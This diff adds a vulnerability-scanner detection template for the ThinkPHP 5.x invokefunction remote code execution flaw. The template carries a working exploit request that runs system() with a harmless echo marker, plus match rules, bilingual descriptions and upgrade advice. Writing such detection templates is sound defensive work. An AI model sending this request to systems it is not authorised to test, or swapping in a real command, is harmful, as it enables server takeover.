@@ -1,0 +1,70 @@
+Id: null
+VulnIde: vuln-yh-thinkphp-5-invokefunction-rce
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+- Method: GET
+  Url: /index.php?s=index/\think\app/invokefunction&function=call_user_func_array&vars[0]=system&vars[1][]=echo TSS_TP5_INVK_4K8W22_OK
+  Headers: |
+    User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+  Remark: thinkphp 5.x（5.0/5.1）路由兼容模式解析缺陷：s 参数中的 \think\app 类被反射调用 invokefunction，以 call_user_func_array 执行 system，vars[1][] 为命令参数（echo 唯一标记回显，无破坏性）
+MatchRules:
+- MatchType: text
+  ResponseIndex: 0
+  Target: body
+  Condition: contains
+  Content: TSS_TP5_INVK_4K8W22_OK
+  Logic: and
+  Remark: 命令执行结果回显的唯一标记串（页面不会自然出现，非路径回显）
+- MatchType: text
+  ResponseIndex: -100
+  Target: body
+  Condition: not_contains
+  Content: "index.php"
+  Logic: and
+  SpecialRules: []
+
+TestDepth: single-domain
+Verification: verified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: '9.8'
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+Fingerprint: ThinkPHP
+Lang: [php]
+Tech: [thinkphp]
+Tags: [rce, thinkphp]
+TagStatus: reviewed
+References: https://github.com/vulhub/vulhub/tree/master/thinkphp/5-rce
+PocType: yaml
+PocNum: 1
+Hash: ''
+Languages:
+  cn:
+    Name: ThinkPHP 5.x invokefunction 远程代码执行漏洞（CNVD-2018-24942）
+    Description: |-
+      ThinkPHP 5.0.x（<= 5.0.23）与 5.1.x（<= 5.1.30）框架路由兼容模式（s 参数）解析时，
+      可通过 s=index/\think\app/invokefunction 反射调用 App 类的 invokeFunction 方法，
+      以 call_user_func_array 执行任意函数（如 system），导致远程命令执行。
+      【判定依据】响应体出现命令执行回显的唯一标记串 TSS_TP5_INVK_4K8W22_OK
+      （echo 输出，非路径回显；修复版路由解析失败不会回显该标记）。
+      【已知欠债】目标禁用 system 函数时本 payload 不回显，需换用其他函数人工复测。
+    Solution: 升级 ThinkPHP 至 5.0.24+ / 5.1.31+；升级受限时可过滤 s 参数中的反斜杠与类调用表达式。
+    AffectedProducts: ThinkPHP 5.0.x <= 5.0.23, ThinkPHP 5.1.x <= 5.1.30
+  en:
+    Name: ThinkPHP 5.x invokefunction RCE (CNVD-2018-24942)
+    Description: |-
+      ThinkPHP 5.0.x (<= 5.0.23) and 5.1.x (<= 5.1.30) route compatibility mode (s parameter)
+      allows invoking App::invokeFunction via s=index/\think\app/invokefunction, executing
+      arbitrary functions (e.g. system) through call_user_func_array, leading to RCE.
+      [Judgment basis] The response body contains the unique command-output marker
+      TSS_TP5_INVK_4K8W22_OK (echo output, not a path echo; patched routes fail to resolve
+      and never echo the marker).
+      [Known gap] Misses when system() is disabled; alternate functions need manual retest.
+    Solution: Upgrade ThinkPHP to 5.0.24+ / 5.1.31+; otherwise filter backslashes and class-invocation expressions in the s parameter.
+    AffectedProducts: ThinkPHP 5.0.x <= 5.0.23, ThinkPHP 5.1.x <= 5.1.30
+DefaultLanguage: cn
+AddTime: 2026-11-21T21:30:00+08:00
